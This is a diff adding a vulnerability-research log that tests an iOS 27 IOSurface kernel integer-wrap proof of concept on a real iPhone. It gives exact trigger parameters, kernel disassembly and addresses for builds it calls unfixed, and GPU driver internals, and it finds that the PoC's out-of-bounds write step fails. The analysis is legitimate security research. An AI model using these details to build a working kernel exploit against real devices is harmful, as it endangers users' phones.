@@ -1,0 +1,155 @@
+# F1OOB live test on MiPhone — iOS 27.0.1 / 24A446 — 2026-11-07
+
+Device: iPhone14,6 (iPhone SE 3), 27.0.1 / 24A446, uid 501 (mobile).
+Harness: in-app `f1test` command (JBApp/SSHServer.swift), Release build installed
+with `devicectl`, commands driven over the app's SSH listener on device.local:2224.
+PoC under test: F1OOB-PoC/main.m (IOSurface compressed-plane 32-bit wrap).
+
+## 1. Surface creation — the wrap is accepted, the no-wrap control is rejected
+
+```
+$ ssh spby@device.local "f1test"
+f1test — IOSurface compressed-plane 32-bit wrap (PoC F1OOB)
+
+  wrap : header=0x40000000 data=0x4000 slices=4 alloc=0x10000 -> (h+d)*s = 0x100010000 -> 0x10000
+  ctrlw: header=0x4000     data=0x4000 slices=4 alloc=0x10000 -> 0x20000 (must be rejected)
+  normal: plain 64x64 BGRA, no plane info (AGX control)
+  IOSurfaceCreate wrap: OK id=11 allocSize=0x10000
+  IOSurfaceCreate ctrl: returned NULL
+  raw sel0 normal: kr=0x00000000 outSz=0xc68 id=16
+    sliceCount=0x0 headerPerSlice=0x0 dataPerSlice=0x0 planeSize=0x0
+  raw sel0 wrap: kr=0x00000000 outSz=0xc68 id=17
+    sliceCount=0x4 headerPerSlice=0x40000000 dataPerSlice=0x4000 planeSize=0x40
+  raw sel0 ctrlw: kr=0xe00002c2 outSz=0xc68 id=0
+  verdict: wrap ACCEPTED, ctrlw rejected (yes)
+```
+
+The wrap case is accepted through both paths: public `IOSurfaceCreate` (id=11,
+allocSize=0x10000) and the raw `IOSurfaceRoot` sel0 XML path (id=17, with
+sliceCount=4, headerPerSlice=0x40000000, dataPerSlice=0x4000 echoed back).
+The same geometry with headerPerSlice=0x4000 (needing 0x20000 for a 0x10000
+allocation) is rejected with 0xe00002c2 (kIOReturnBadArgument). Acceptance is
+therefore specific to the 32-bit wrap, not to the request shape.
+
+## 2. AGX resource construction on the accepted surface
+
+Important: the PoC keeps its `IOSurfaceRoot` connection open and calls
+`IOSurfaceLookup(sid)` before `agx_map()`. `f1test` now does the same (one
+connection kept open for both surface creations and the AGX call). Closing the
+connection releases the surface, and a later lookup then reports "invalid
+IOSurface ID" — an earlier harness that closed per-surface looked like an AGX
+rejection but was a dead-surface artifact.
+
+```
+$ ssh spby@device.local "f1test agx"
+...
+  AGX open(type=1) kr=0x00000000 conn=0x52e7
+  AGX sel8(type=0x82,normal sid=16): kr=0x00000000 gpuVA=0x1500000000 span=0x4000
+  AGX sel8(type=0x82,wrap sid=17): kr=0x00000000 gpuVA=0x1500008000 span=0x10000
+```
+
+Both succeed. The exported resource length (`out+0x28`) tracks the IOSurface
+allocation size, not the wrapped logical geometry:
+
+- plain 64x64 BGRA  : alloc 0x4000  -> span 0x4000
+- F1 wrap surface   : alloc 0x10000 -> span 0x10000 (NOT 0x100010000)
+
+So the 4 GiB + 64 KiB logical region is not reflected in the resource the GPU
+driver builds.
+
+## 3. Kernel bug — 24A446, IOSurface kext, plane-size validation
+
+Function starts 0xfffffff009c41888. The 32-bit sum/product:
+
+```
+0xfffffff009c42e64  str      w8,  [x26, #0x38]   ; headerRegionBytesPerSlice = w8
+0xfffffff009c42e68  ldr      w9,  [x26, #0x34]   ; dataRegionBytesPerSlice
+0xfffffff009c42e6c  add      w11, w9, w8         ; 32-bit add
+0xfffffff009c42e70  ldr      w10, [x19, #0x3b8]  ; SliceCount
+0xfffffff009c42e74  mul      w12, w11, w10       ; 32-bit multiply -> product mod 2^32
+0xfffffff009c42e78  ldr      x11, [sp, #0x78]
+0xfffffff009c42e7c  ldr      x11, [x11, #0x28]   ; x11 = allocation size
+0xfffffff009c42e80  cmp      x11, x12            ; compare alloc (64-bit) with truncated product
+0xfffffff009c42e84  b.lo     #0xfffffff009c445b0 ; reject if alloc < product
+```
+
+With data=0x4000, header=0x40000000, slices=4 the product is 0x100010000, which
+truncates to 0x10000 and passes an alloc=0x10000 check.
+
+Same instruction sequence, unfixed, in the newer kernels:
+
+- 27.2  24B119 : add @0xfffffff009c7f03c, mul @0xfffffff009c7f044, cmp @0xfffffff009c7f050
+- 27.3  24C5037i: add @0xfffffff009d487bc, mul @0xfffffff009d487c4, cmp @0xfffffff009d487d0
+
+## 4. AGX sel8 type-0x82 pipeline
+
+`AGXAcceleratorG14P` type-1 client dispatches through the IOGPU tables
+(A @0xfffffff007ff8ca0, B @0xfffffff007ff91e0, 56 rows of 0x18). Selector 8 is
+identical in both tables: fn 0xfffffff00996da6c, `si=0 st=ANY so=0 sto=ANY`
+(handler does its own validation).
+
+Handler (variadic structure I/O; the raw IOConnectCallMethod path is taken
+because `structureInputDescriptor` [args+0x40] is NULL):
+
+```
+0x996da9c  ldr  x23, [x2, #0x58]     ; structure output pointer
+0x996daa0  ldr  x0,  [x2, #0x40]     ; structureInputDescriptor (NULL for raw)
+0x996daa4  cbz  x0, 0x996db1c
+0x996db20  ldr  w3,  [x22, #0x38]    ; structureInputSize
+0x996db24  ldr  x24, [x22, #0x30]    ; structureInput
+0x996db2c  cmp  w3, #0x58
+0x996db30  ccmp x23, #0, #4, hs      ; require output pointer != NULL
+0x996db38  add  x4,  x22, #0x60      ; &structureOutputSize
+0x996db48  bl   0x9970324           ; -> core 0x998c910
+```
+
+The gate passes for a plain `IOConnectCallMethod` (verified: the return code
+changes with the type byte — 0x82 vs 0x80/0x00/0x01/0x83/0x02 — so the core is
+reached, not short-circuited).
+
+Core = IOGPUDevice::new_resource (log string at 0xfffffff007835b4c):
+
+```
+0x998c940  cmp  x3, #0x58 ; b.lo fail
+0x998c94c  ldr  w8, [x4]              ; structureOutputSize
+0x998c950  ldr  x0, [x0, #0x48]       ; device
+0x998c954  ldr  w9, [x0, #0x22c]
+0x998c958  add  x9, x9, #0x58
+0x998c95c  cmp  x9, x8 ; b.hi fail
+0x998c970  ldr  w8, [x1]              ; resource type
+0x998c974  tst  w8, #0xf
+0x998c980  cmp  w8, #0x82
+0x998c988  ldr  w1, [x23, #0x38]      ; IOSurface ID
+0x998c98c  ldr  x2, [x22, #0x50]
+0x998c990  bl   0x999ba40            ; lookup IOSurface ID -> resource
+0x998c994  cbz  x0, 0x998cb98        ; miss -> "invalid IOSurface ID 0x%x" -> 0xe00002c2
+```
+
+On success the exported length is `[resource getLength]` -> 0x9978c8c, which
+walks type-0x82 links (`ldr x0,[x0,#0x30]`) to the leaf and returns
+`[leaf+0x78]`. For the wrap surface that leaf length is 0x10000 = alloc size.
+
+## 5. Why the PoC's Metal step cannot prove an OOB
+
+The PoC wraps the 64 KiB IOSurface in a 64 KiB MTLBuffer (`f1buf`), creates a
+victim buffer, then:
+
+```
+uint64_t delta = victimga - f1ga;
+if (delta < agx_span) { idx = delta/4; ... buf[idx] = marker; }
+```
+
+With agx_span = 0x10000 (measured above) the guard admits only `delta` values
+strictly less than the 64 KiB buffer length, i.e. only in-bounds writes into
+`f1buf` itself. The condition for a cross-object write (`f1buf.length <= delta <
+agx_span`) is empty because `agx_span == f1buf.length == 0x10000`. On 24A446 the
+PoC's own exploit path therefore cannot touch the victim buffer, and no kernel
+write is performed (uid stays 501, no panic).
+
+## 6. cfuzz caveat
+
+`cfuzz` randomizes `scalarInput` each iteration. IOSurfaceRoot sel0 rejects
+`high32(scalarInput[0]) != 0` at 0xfffffff009c5f210 before reading the structure
+input, so randomized runs against sel0 are a "content-independent" artifact of
+the scalar, not a parser rejection. Direct `IOConnectCallMethod` with
+`scalarInput[0]=0` reaches `OSUnserializeXML` and succeeds (above).
